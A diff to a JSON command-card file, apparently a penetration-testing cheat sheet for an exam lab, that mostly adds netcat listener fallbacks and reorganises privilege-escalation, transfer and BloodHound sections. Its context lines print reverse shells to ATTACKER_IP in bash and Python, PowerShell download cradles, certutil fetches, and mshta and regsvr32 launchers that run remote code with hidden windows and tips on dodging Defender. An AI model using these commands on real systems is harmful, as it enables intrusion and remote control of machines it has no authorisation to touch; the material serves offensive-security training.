@@ -11589,6 +11589,10 @@
     "explanation": "Listener first, every time. 443 is a privileged port, hence the sudo - and it is the port most likely to be allowed out"
    },
    {
+    "cmd": "sudo nc -lvnp 443",
+    "explanation": "Use when: rlwrap missing - same listener without it"
+   },
+   {
     "cmd": "bash -i >& /dev/tcp/ATTACKER_IP/443 0>&1",
     "explanation": "Bash reverse shell, the most reliable payload on a Linux target"
    },
@@ -11681,6 +11685,10 @@
     "cmd": "sudo rlwrap nc -lvnp 443",
     "explanation": "The same listener wrapped in readline, so you get arrow keys and command history before you have a real TTY",
     "note": "rlwrap and the stty upgrade dance on the shell-stabilisation card interact badly; pick one."
+   },
+   {
+    "cmd": "sudo nc -lvnp 443",
+    "explanation": "Use when: rlwrap missing - same listener without it"
    },
    {
     "cmd": "python3 -c 'import socket,subprocess,os;s=socket.socket();s.connect((\"ATTACKER_IP\",443));os.dup2(s.fileno(),0);os.dup2(s.fileno(),1);os.dup2(s.fileno(),2);subprocess.call([\"/bin/sh\",\"-i\"])'",
@@ -12001,6 +12009,10 @@
    {
     "cmd": "sudo rlwrap nc -lvnp 443",
     "explanation": "Only now the reverse shell: listener up, then the payload from the shells card. Then local.txt before anything else"
+   },
+   {
+    "cmd": "sudo nc -lvnp 443",
+    "explanation": "Use when: rlwrap missing - same listener without it"
    }
   ],
   "workflow": true,
@@ -15625,11 +15637,12 @@
     "section": "ON THE BOX"
    },
    {
-    "cmd": "remmina -n",
-    "explanation": "Connect with Remmina, with ~/evil shared (profile → Advanced → Share folder). It appears as \\\\tsclient\\evil",
+    "cmd": "",
+    "explanation": "Connect with your Remmina profile (~/evil shared → \\\\tsclient\\evil)",
     "section": "ON THE BOX",
     "route": "RDP",
-    "env": "kali"
+    "env": "kali",
+    "step": true
    },
    {
     "cmd": "xfreerdp3 /v:$IP /u:'<USER>' /p:'<PASS>' /cert:ignore /dynamic-resolution /drive:evil,/home/mark/evil",
@@ -16053,6 +16066,15 @@
     "env": "kali"
    },
    {
+    "cmd": "sudo nc -lvnp 443",
+    "explanation": "Same listener without rlwrap",
+    "section": "KALI",
+    "route": "evil-winrm",
+    "env": "kali",
+    "fallback": true,
+    "useWhen": "rlwrap missing"
+   },
+   {
     "cmd": "cd ~/evil && python3 -m http.server 8081",
     "explanation": "certutil's ERROR_WINHTTP_CANNOT_CONNECT means this was not running. ~/evil already holds PrintSpoofer64.exe, GodPotato-NET4.exe and nc.exe",
     "section": "KALI",
@@ -16067,11 +16089,21 @@
     "env": "kali"
    },
    {
-    "cmd": "remmina -n",
-    "explanation": "Connect with Remmina, with ~/evil shared (profile → Advanced → Share folder). It appears as \\\\tsclient\\evil",
+    "cmd": "sudo nc -lvnp 443",
+    "explanation": "Same listener without rlwrap",
+    "section": "KALI",
+    "route": "Rev shell (cmd)",
+    "env": "kali",
+    "fallback": true,
+    "useWhen": "rlwrap missing"
+   },
+   {
+    "cmd": "",
+    "explanation": "Connect with your Remmina profile (~/evil shared → \\\\tsclient\\evil)",
     "section": "KALI",
     "route": "RDP",
-    "env": "kali"
+    "env": "kali",
+    "step": true
    },
    {
     "cmd": "xfreerdp3 /v:$IP /u:'<USER>' /p:'<PASS>' /cert:ignore /dynamic-resolution /drive:evil,/home/mark/evil",
@@ -16586,11 +16618,12 @@
     "section": "FIRST LOOK"
    },
    {
-    "cmd": "remmina -n",
-    "explanation": "Connect with Remmina, with ~/evil shared (profile → Advanced → Share folder). It appears as \\\\tsclient\\evil",
+    "cmd": "",
+    "explanation": "Connect with your Remmina profile (~/evil shared → \\\\tsclient\\evil)",
     "section": "TRANSFER",
     "route": "RDP",
-    "env": "kali"
+    "env": "kali",
+    "step": true
    },
    {
     "cmd": "xfreerdp3 /v:$IP /u:'<USER>' /p:'<PASS>' /cert:ignore /dynamic-resolution /drive:evil,/home/mark/evil",
@@ -16730,38 +16763,26 @@
     "useWhen": "you are time-boxed - fast mode skips the slow filesystem searches"
    },
    {
-    "cmd": "type C:\\Windows\\Temp\\wp.txt | findstr /i /c:\"SeImpersonate\" /c:\"SeBackup\" /c:\"SeRestore\" /c:\"AlwaysInstallElevated\" /c:\"Unquoted\" /c:\"Modifiable\" /c:\"password\" /c:\"cmdkey\"",
-    "explanation": "First read of the file: the eight words that have ended exam machines. Then the reading card for the rest of it",
-    "section": "RUN"
-   },
-   {
-    "cmd": "download C:\\Windows\\Temp\\wp.txt wp.txt",
-    "explanation": "Inside evil-winrm: pull the capture back to Kali. From a plain shell use the nc or smbserver route on the File Transfers card",
-    "section": "RUN"
-   },
-   {
-    "cmd": "peasread wp.txt",
-    "explanation": "Peasread 2.0 on the capture: token privileges, AlwaysInstallElevated, AutoLogon, unquoted and modifiable services, DLL hijack folders, PowerShell history and stored credentials first, each with the next command. It reads PowerShell and cmd captures that the PEASS-ng parsers crash on",
-    "env": "kali",
-    "section": "RUN"
-   },
-   {
     "cmd": "powershell -ep bypass -c \"IEX(New-Object Net.WebClient).DownloadString('http://ATTACKER_IP:8081/PowerUp.ps1'); Invoke-AllChecks\"",
     "explanation": "PowerUp Invoke-AllChecks - in-memory, focused on service misconfigs and autologon creds",
     "note": "Fileless, so it often survives where the WinPEAS EXE is caught.",
-    "section": "POWERUP",
-    "route": "evil-winrm / rev shell"
+    "section": "RUN",
+    "route": "evil-winrm / rev shell",
+    "fallback": true,
+    "useWhen": "winPEAS is caught by AV - PowerUp runs in memory"
    },
    {
     "cmd": "copy \\\\tsclient\\evil\\PowerUp.ps1 C:\\Windows\\Temp\\PowerUp.ps1",
     "explanation": "On the box: PowerUp from the shared drive",
-    "section": "POWERUP",
-    "route": "RDP"
+    "section": "RUN",
+    "route": "RDP",
+    "fallback": true,
+    "useWhen": "winPEAS is caught by AV - PowerUp from the shared drive"
    },
    {
     "cmd": "powershell -c \"iwr http://ATTACKER_IP:8081/PowerUp.ps1 -OutFile C:\\Windows\\Temp\\PowerUp.ps1\"",
     "explanation": "Pull it over HTTP instead",
-    "section": "POWERUP",
+    "section": "RUN",
     "route": "RDP",
     "fallback": true,
     "useWhen": "\\\\tsclient is empty or drive redirection is blocked - dir \\\\tsclient shows the share name if it isn't evil"
@@ -16769,25 +16790,29 @@
    {
     "cmd": "cmd /c \"dir C:\\Windows\\Temp\\PowerUp.ps1\"",
     "explanation": "Not there = the download failed or Defender ate it. Running it anyway gives 'Error: 2' (file not found).",
-    "section": "POWERUP",
-    "route": "RDP"
+    "section": "RUN",
+    "route": "RDP",
+    "fallback": true
    },
    {
     "cmd": "powershell -ep bypass -c \"Import-Module C:\\Windows\\Temp\\PowerUp.ps1; Invoke-AllChecks\"",
     "explanation": "PowerUp Invoke-AllChecks from the copied file - service misconfigs and autologon creds",
-    "section": "POWERUP",
-    "route": "RDP"
+    "section": "RUN",
+    "route": "RDP",
+    "fallback": true
    },
    {
     "cmd": "copy \\\\tsclient\\evil\\Seatbelt.exe C:\\Windows\\Temp\\sb.exe",
     "explanation": "On the box: Seatbelt from the shared drive",
-    "section": "SEATBELT",
-    "route": "RDP"
+    "section": "RUN",
+    "route": "RDP",
+    "fallback": true,
+    "useWhen": "you want a second, security-focused survey (Seatbelt)"
    },
    {
     "cmd": "certutil -urlcache -f http://ATTACKER_IP:8081/Seatbelt.exe C:\\Windows\\Temp\\sb.exe",
     "explanation": "Pull it over HTTP instead (python3 -m http.server 8081 in ~/evil)",
-    "section": "SEATBELT",
+    "section": "RUN",
     "route": "RDP",
     "fallback": true,
     "useWhen": "\\\\tsclient is empty or drive redirection is blocked - dir \\\\tsclient shows the share name if it isn't evil"
@@ -16795,20 +16820,21 @@
    {
     "cmd": "powershell -c \"iwr http://ATTACKER_IP:8081/Seatbelt.exe -OutFile C:\\Windows\\Temp\\sb.exe\"",
     "explanation": "The PowerShell form",
-    "section": "SEATBELT",
+    "section": "RUN",
     "route": "RDP",
     "fallback": true
    },
    {
     "cmd": "certutil -urlcache -f http://ATTACKER_IP:8081/Seatbelt.exe C:\\Windows\\Temp\\sb.exe",
     "explanation": "Seatbelt from ~/evil (python3 -m http.server 8081 on Kali)",
-    "section": "SEATBELT",
-    "route": "evil-winrm / rev shell"
+    "section": "RUN",
+    "route": "evil-winrm / rev shell",
+    "fallback": true
    },
    {
     "cmd": "powershell -c \"iwr http://ATTACKER_IP:8081/Seatbelt.exe -OutFile C:\\Windows\\Temp\\sb.exe\"",
     "explanation": "The PowerShell form",
-    "section": "SEATBELT",
+    "section": "RUN",
     "route": "evil-winrm / rev shell",
     "fallback": true,
     "useWhen": "certutil is blocked or Defender deleted the file"
@@ -16816,17 +16842,37 @@
    {
     "cmd": "cmd /c \"dir C:\\Windows\\Temp\\sb.exe\"",
     "explanation": "Not there = the download failed or Defender ate it. Running it anyway gives 'Error: 2' (file not found).",
-    "section": "SEATBELT"
+    "section": "RUN",
+    "fallback": true
    },
    {
     "cmd": "C:\\Windows\\Temp\\sb.exe -group=all",
     "explanation": "Seatbelt -group=all - security-focused host survey",
-    "section": "SEATBELT"
+    "section": "RUN",
+    "fallback": true
    },
    {
     "cmd": "powershell -ep bypass -c \"IEX(New-Object Net.WebClient).DownloadString('http://ATTACKER_IP:8081/PrivescCheck.ps1'); Invoke-PrivescCheck -Extended\"",
     "explanation": "PrivescCheck -Extended - another in-memory PowerShell check, a good alternative to PowerUp",
-    "section": "SEATBELT"
+    "section": "RUN",
+    "fallback": true,
+    "useWhen": "PowerUp is caught too - PrivescCheck is another in-memory check"
+   },
+   {
+    "cmd": "type C:\\Windows\\Temp\\wp.txt | findstr /i /c:\"SeImpersonate\" /c:\"SeBackup\" /c:\"SeRestore\" /c:\"AlwaysInstallElevated\" /c:\"Unquoted\" /c:\"Modifiable\" /c:\"password\" /c:\"cmdkey\"",
+    "explanation": "First read of the file: the eight words that have ended exam machines. Then the reading card for the rest of it",
+    "section": "READ"
+   },
+   {
+    "cmd": "download C:\\Windows\\Temp\\wp.txt wp.txt",
+    "explanation": "Inside evil-winrm: pull the capture back to Kali. From a plain shell use the nc or smbserver route on the File Transfers card",
+    "section": "READ"
+   },
+   {
+    "cmd": "peasread wp.txt",
+    "explanation": "Peasread 2.0 on the capture: token privileges, AlwaysInstallElevated, AutoLogon, unquoted and modifiable services, DLL hijack folders, PowerShell history and stored credentials first, each with the next command. It reads PowerShell and cmd captures that the PEASS-ng parsers crash on",
+    "env": "kali",
+    "section": "READ"
    }
   ],
   "seeAlso": [
@@ -17034,11 +17080,12 @@
     "section": "FIND"
    },
    {
-    "cmd": "remmina -n",
-    "explanation": "Connect with Remmina, with ~/evil shared (profile → Advanced → Share folder). It appears as \\\\tsclient\\evil",
+    "cmd": "",
+    "explanation": "Connect with your Remmina profile (~/evil shared → \\\\tsclient\\evil)",
     "section": "TRANSFER",
     "route": "RDP",
-    "env": "kali"
+    "env": "kali",
+    "step": true
    },
    {
     "cmd": "xfreerdp3 /v:$IP /u:'<USER>' /p:'<PASS>' /cert:ignore /dynamic-resolution /drive:evil,/home/mark/evil",
@@ -17170,18 +17217,24 @@
    {
     "cmd": "powershell -c \"Test-NetConnection -Port <PORT> <HOST>\"",
     "explanation": "Port check from a Windows foothold with nothing uploaded - the course method when you cannot run nmap there",
-    "section": "NOTHING UPLOADED"
+    "section": "FORWARD",
+    "fallback": true,
+    "useWhen": "you cannot upload anything - check one port with what is on the box"
    },
    {
     "cmd": "powershell -c \"1..1024 | % {echo ((New-Object Net.Sockets.TcpClient).Connect('<HOST>',$_)) 'open ' + $_} 2>$null\"",
     "explanation": "A range scan in pure .NET. Slow, but it needs no binary and no outbound connection of its own",
-    "section": "NOTHING UPLOADED"
+    "section": "FORWARD",
+    "fallback": true,
+    "useWhen": "no binary allowed and you need a range - slow, but nothing to upload"
    },
    {
     "cmd": "netsh interface portproxy add v4tov4 listenport=8888 listenaddress=0.0.0.0 connectport=8888 connectaddress=127.0.0.1",
     "explanation": "Windows built-in portproxy - forward the port with no extra tooling",
     "note": "Opens the port externally on the target (listenaddress 0.0.0.0), which is noisier than a reverse tunnel; remove it afterwards.",
-    "section": "NOTHING UPLOADED"
+    "section": "FORWARD",
+    "fallback": true,
+    "useWhen": "you are admin and want the forward without uploading chisel"
    }
   ],
   "conditional": {
@@ -17820,7 +17873,9 @@
    {
     "cmd": "Get-CimInstance -Class win32_quickfixengineering | Where-Object { $_.Description -eq \"Security Update\" }",
     "explanation": "Which patches are actually installed. Match the exploit to the build before running anything that can crash the box",
-    "section": "IDENTIFY"
+    "section": "IDENTIFY",
+    "fallback": true,
+    "useWhen": "wmic and Get-HotFix are denied - query the WMI class directly"
    }
   ],
   "links": [
@@ -17893,7 +17948,9 @@
    {
     "cmd": "systeminfo",
     "explanation": "Full systeminfo dump when you need the complete hotfix list and environment",
-    "section": "IDENTIFY"
+    "section": "IDENTIFY",
+    "fallback": true,
+    "useWhen": "you need the full hotfix list saved for wesng on Kali"
    },
    {
     "cmd": "python3 wes.py sysinfo.txt -i \"Elevation of Privilege\" --exploits-only",
@@ -17902,11 +17959,12 @@
     "section": "IDENTIFY"
    },
    {
-    "cmd": "remmina -n",
-    "explanation": "Connect with Remmina, with ~/evil shared (profile → Advanced → Share folder). It appears as \\\\tsclient\\evil",
+    "cmd": "",
+    "explanation": "Connect with your Remmina profile (~/evil shared → \\\\tsclient\\evil)",
     "section": "TRANSFER",
     "route": "RDP",
-    "env": "kali"
+    "env": "kali",
+    "step": true
    },
    {
     "cmd": "xfreerdp3 /v:$IP /u:'<USER>' /p:'<PASS>' /cert:ignore /dynamic-resolution /drive:evil,/home/mark/evil",
@@ -18064,11 +18122,12 @@
     "env": "kali"
    },
    {
-    "cmd": "remmina -n",
-    "explanation": "Connect with Remmina, with ~/evil shared (profile → Advanced → Share folder). It appears as \\\\tsclient\\evil",
+    "cmd": "",
+    "explanation": "Connect with your Remmina profile (~/evil shared → \\\\tsclient\\evil)",
     "section": "SHELL",
     "route": "RDP session on the box",
-    "env": "kali"
+    "env": "kali",
+    "step": true
    },
    {
     "cmd": "xfreerdp3 /v:$IP /u:'<USER>' /p:'<PASS>' /cert:ignore /dynamic-resolution /drive:evil,/home/mark/evil",
@@ -19693,11 +19752,12 @@
     "env": "kali"
    },
    {
-    "cmd": "remmina -n",
-    "explanation": "Connect with Remmina, with ~/evil shared (profile → Advanced → Share folder). It appears as \\\\tsclient\\evil",
+    "cmd": "",
+    "explanation": "Connect with your Remmina profile (~/evil shared → \\\\tsclient\\evil)",
     "section": "SHELL",
     "route": "RDP session on the box",
-    "env": "kali"
+    "env": "kali",
+    "step": true
    },
    {
     "cmd": "xfreerdp3 /v:$IP /u:'<USER>' /p:'<PASS>' /cert:ignore /dynamic-resolution /drive:evil,/home/mark/evil",
@@ -21277,7 +21337,9 @@
    {
     "cmd": "bloodhound-python -u '<USER>' -p '<PASS>' -d <DOMAIN> -ns <DC_IP> --dns-tcp -c All --zip",
     "explanation": "--dns-tcp is what makes collection work through a tunnel: DNS over UDP does not survive a SOCKS pivot",
-    "section": "FROM KALI"
+    "section": "FROM KALI",
+    "fallback": true,
+    "useWhen": "you collect through a tunnel - DNS over UDP does not survive it"
    },
    {
     "cmd": "bloodhound-ce-python -u 'user' -p 'password' -d domain.local -ns $DC_IP -c All --zip",
@@ -21289,7 +21351,9 @@
    {
     "cmd": "bloodhound-python -u 'user' -p 'password' -d domain.local -ns $DC_IP -c Session,LoggedOn,LocalAdmin --zip",
     "explanation": "Re-collect only the host-dependent methods after you gain admin somewhere",
-    "section": "FROM KALI"
+    "section": "FROM KALI",
+    "fallback": true,
+    "useWhen": "you gained admin somewhere - re-collect the host-dependent data"
    }
   ],
   "expected": "Progress lines per collection method, then a zip such as 20261125_bloodhound.zip. Some methods reporting partial or failed collection is normal for a non-privileged account.",
@@ -21311,16 +21375,19 @@
   "install": "BloodHound CE and legacy BloodHound are different products with different ingestors and are not interchangeable. CE (current) runs as a web app and ingests the zip through its own UI; legacy BloodHound 4.x is a desktop app backed by neo4j. Check which one you have before collecting.",
   "alternatives": [
    {
-    "cmd": "remmina -n",
-    "explanation": "Connect with Remmina, with ~/evil shared (profile → Advanced → Share folder). It appears as \\\\tsclient\\evil",
-    "section": "ON THE BOX",
+    "cmd": "",
+    "explanation": "Connect with your Remmina profile (~/evil shared → \\\\tsclient\\evil)",
+    "section": "FROM KALI",
     "route": "RDP",
-    "env": "kali"
+    "env": "kali",
+    "fallback": true,
+    "useWhen": "Kali cannot reach the DC, or you need session data a remote collector cannot get - collect on the box",
+    "step": true
    },
    {
     "cmd": "xfreerdp3 /v:$IP /u:'<USER>' /p:'<PASS>' /cert:ignore /dynamic-resolution /drive:evil,/home/mark/evil",
     "explanation": "Same session from the command line, ~/evil mapped as \\\\tsclient\\evil",
-    "section": "ON THE BOX",
+    "section": "FROM KALI",
     "route": "RDP",
     "env": "kali",
     "fallback": true,
@@ -21329,13 +21396,14 @@
    {
     "cmd": "copy \\\\tsclient\\evil\\SharpHound.exe C:\\Windows\\Temp\\sh.exe",
     "explanation": "On the box: SharpHound from the shared drive",
-    "section": "ON THE BOX",
-    "route": "RDP"
+    "section": "FROM KALI",
+    "route": "RDP",
+    "fallback": true
    },
    {
     "cmd": "certutil -urlcache -f http://ATTACKER_IP:8081/SharpHound.exe C:\\Windows\\Temp\\sh.exe",
     "explanation": "Pull it over HTTP instead (python3 -m http.server 8081 in ~/evil)",
-    "section": "ON THE BOX",
+    "section": "FROM KALI",
     "route": "RDP",
     "fallback": true,
     "useWhen": "\\\\tsclient is empty or drive redirection is blocked - dir \\\\tsclient shows the share name if it isn't evil"
@@ -21343,20 +21411,21 @@
    {
     "cmd": "powershell -c \"iwr http://ATTACKER_IP:8081/SharpHound.exe -OutFile C:\\Windows\\Temp\\sh.exe\"",
     "explanation": "The PowerShell form",
-    "section": "ON THE BOX",
+    "section": "FROM KALI",
     "route": "RDP",
     "fallback": true
    },
    {
     "cmd": "certutil -urlcache -f http://ATTACKER_IP:8081/SharpHound.exe C:\\Windows\\Temp\\sh.exe",
     "explanation": "SharpHound from ~/evil (python3 -m http.server 8081 on Kali)",
-    "section": "ON THE BOX",
-    "route": "evil-winrm / rev shell"
+    "section": "FROM KALI",
+    "route": "evil-winrm / rev shell",
+    "fallback": true
    },
    {
     "cmd": "powershell -c \"iwr http://ATTACKER_IP:8081/SharpHound.exe -OutFile C:\\Windows\\Temp\\sh.exe\"",
     "explanation": "The PowerShell form",
-    "section": "ON THE BOX",
+    "section": "FROM KALI",
     "route": "evil-winrm / rev shell",
     "fallback": true,
     "useWhen": "certutil is blocked or Defender deleted the file"
@@ -21364,25 +21433,29 @@
    {
     "cmd": "cmd /c \"dir C:\\Windows\\Temp\\sh.exe\"",
     "explanation": "Not there = the download failed or Defender ate it. Running it anyway gives 'Error: 2' (file not found).",
-    "section": "ON THE BOX"
+    "section": "FROM KALI",
+    "fallback": true
    },
    {
     "cmd": "C:\\Windows\\Temp\\sh.exe -c All",
     "explanation": "Run it - the zip lands in the current directory",
-    "section": "ON THE BOX",
-    "note": "Match the SharpHound version to your BloodHound version: CE and legacy need different builds."
+    "section": "FROM KALI",
+    "note": "Match the SharpHound version to your BloodHound version: CE and legacy need different builds.",
+    "fallback": true
    },
    {
     "cmd": "powershell -ep bypass -c \"Import-Module .\\Sharphound.ps1; Invoke-BloodHound -CollectionMethod All -OutputDirectory C:\\Users\\Public\\ -OutputPrefix audit\"",
     "explanation": "Collect from the host itself, which is the course method and the only one that works without a route back to Kali",
-    "section": "ON THE BOX",
+    "section": "FROM KALI",
     "fallback": true,
     "useWhen": "you have Sharphound.ps1 on the box instead of the EXE"
    },
    {
     "cmd": "powershell -ep bypass -c \"Import-Module .\\PowerView.ps1; Find-LocalAdminAccess; Get-NetSession -ComputerName <HOST>\"",
     "explanation": "Where your user is already a local admin, and who is logged on. Neither needs BloodHound",
-    "section": "ON THE BOX"
+    "section": "FROM KALI",
+    "fallback": true,
+    "useWhen": "BloodHound is not up yet - find local admin access and sessions with PowerView"
    },
    {
     "cmd": "sudo docker compose -f /opt/bloodhound/docker-compose.yml up -d",
@@ -24532,6 +24605,10 @@
     "explanation": "Runs on KALI, before the callback. rlwrap wraps the listener and gives you arrow keys and history — the single cheapest improvement for a Windows shell"
    },
    {
+    "cmd": "sudo nc -lvnp 443",
+    "explanation": "Use when: rlwrap missing - same listener without it"
+   },
+   {
     "cmd": "python3 -c 'import pty;pty.spawn(\"/bin/bash\")' && export TERM=xterm",
     "explanation": "Runs on the TARGET, in the new shell. Spawns a PTY and sets a terminal type (step 1 of the full TTY upgrade)"
    },
@@ -24812,6 +24889,10 @@
    {
     "cmd": "sudo rlwrap nc -lvnp 443",
     "explanation": "Runs on KALI. Catches any stageless payload, and does not count as a Metasploit use"
+   },
+   {
+    "cmd": "sudo nc -lvnp 443",
+    "explanation": "Use when: rlwrap missing - same listener without it"
    }
   ],
   "links": [
@@ -24910,6 +24991,10 @@
     "explanation": "Runs on KALI. Same listener with history and arrow keys — noticeably better for a Windows shell"
    },
    {
+    "cmd": "sudo nc -lvnp 443",
+    "explanation": "Use when: rlwrap missing - same listener without it"
+   },
+   {
     "cmd": "msfvenom -l payloads | grep shell_reverse_tcp",
     "explanation": "List the stageless reverse shell payloads, to get the platform and architecture string right"
    },
@@ -24995,11 +25080,12 @@
   "description": "When PowerShell is blocked or monitored, use native Windows binaries to get a shell. LOLBAS techniques + pre-compiled binaries.",
   "commands": [
    {
-    "cmd": "remmina -n",
-    "explanation": "Connect with Remmina, with ~/evil shared (profile → Advanced → Share folder). It appears as \\\\tsclient\\evil",
+    "cmd": "",
+    "explanation": "Connect with your Remmina profile (~/evil shared → \\\\tsclient\\evil)",
     "section": "TRANSFER",
     "route": "RDP",
-    "env": "kali"
+    "env": "kali",
+    "step": true
    },
    {
     "cmd": "xfreerdp3 /v:$IP /u:'<USER>' /p:'<PASS>' /cert:ignore /dynamic-resolution /drive:evil,/home/mark/evil",
@@ -25099,24 +25185,32 @@
    {
     "cmd": "start /b C:\\Windows\\Temp\\rev.exe",
     "explanation": "Run a payload already on disk without a console window appearing",
-    "section": "OTHER LAUNCHERS"
+    "section": "RUN",
+    "fallback": true,
+    "useWhen": "a payload is already on disk and you want no console window"
    },
    {
     "cmd": "mshta vbscript:Execute(\"CreateObject(\"\"Wscript.Shell\"\").Run \"\"powershell -ep bypass -c IEX(iwr http://ATTACKER_IP:8081/rev.ps1)\"\", 0:close\")",
     "explanation": "mshta running VBScript that in turn launches a PowerShell download cradle — no visible window",
     "note": "Still ends in PowerShell, so anything watching PowerShell still sees it. The quoting here is fragile — doubled quotes are required.",
-    "section": "OTHER LAUNCHERS"
+    "section": "RUN",
+    "fallback": true,
+    "useWhen": "nc.exe is caught on disk - mshta launches a PowerShell cradle instead"
    },
    {
     "cmd": "regsvr32 /s /n /u /i:http://ATTACKER_IP:8081/shell.sct scrobj.dll",
     "explanation": "regsvr32 fetching and running a remote scriptlet",
     "note": "Needs the .sct hosted on your server and reachable from the target.",
-    "section": "OTHER LAUNCHERS"
+    "section": "RUN",
+    "fallback": true,
+    "useWhen": "mshta is blocked - regsvr32 fetches and runs a scriptlet"
    },
    {
     "cmd": "echo Set o=CreateObject(\"Wscript.Shell\"):o.Run \"C:\\Windows\\Temp\\rev.exe\",0 > C:\\Windows\\Temp\\run.vbs && cscript C:\\Windows\\Temp\\run.vbs",
     "explanation": "A small VBScript launcher written with echo, then run with cscript — hidden execution",
-    "section": "OTHER LAUNCHERS"
+    "section": "RUN",
+    "fallback": true,
+    "useWhen": "you need rev.exe started hidden from a VBScript"
    }
   ],
   "seeAlso": null,
@@ -25208,11 +25302,12 @@
   ],
   "alternatives": [
    {
-    "cmd": "remmina -n",
-    "explanation": "Connect with Remmina, with ~/evil shared (profile → Advanced → Share folder). It appears as \\\\tsclient\\evil",
+    "cmd": "",
+    "explanation": "Connect with your Remmina profile (~/evil shared → \\\\tsclient\\evil)",
     "section": "UPLOAD",
     "route": "WIN · RDP / cmd",
-    "env": "kali"
+    "env": "kali",
+    "step": true
    },
    {
     "cmd": "xfreerdp3 /v:$IP /u:'<USER>' /p:'<PASS>' /cert:ignore /dynamic-resolution /drive:evil,/home/mark/evil",
@@ -28943,19 +29038,23 @@
     "explanation": "The listener, before the payload - sudo for ports under 1024"
    },
    {
+    "cmd": "sudo nc -lvnp 443",
+    "explanation": "Use when: rlwrap missing - same listener without it"
+   },
+   {
     "cmd": "echo '' | nc -nvC $IP '<PORT>'",
     "explanation": "Banner from an unknown port"
    },
    {
     "cmd": "curl -sk -D - -o /dev/null http://$IP/",
     "explanation": "Headers only: server, redirects, cookies"
-   },
-   {
-    "cmd": "snmpwalk -v2c -c public $IP",
-    "explanation": "Walk everything; then the user, process and software OIDs"
    }
   ],
   "alternatives": [
+   {
+    "cmd": "snmpwalk -v2c -c public $IP",
+    "explanation": "Walk everything; then the user, process and software OIDs"
+   },
    {
     "cmd": "socat file:`tty`,raw,echo=0 tcp-listen:443",
     "explanation": "A full tty listener; pair with socat exec on the target"
@@ -29152,6 +29251,10 @@
     "cmd": "sudo rlwrap nc -lvnp 443",
     "explanation": "Catch the shell. Start the listener before anything is delivered",
     "note": "Binding port 443 needs root."
+   },
+   {
+    "cmd": "sudo nc -lvnp 443",
+    "explanation": "Use when: rlwrap missing - same listener without it"
    }
   ],
   "links": [
